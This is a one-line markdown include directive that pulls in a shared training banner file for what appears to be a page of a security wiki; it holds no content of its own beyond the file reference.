 {{#include ../../../../../banners/hacktricks-training.md}}
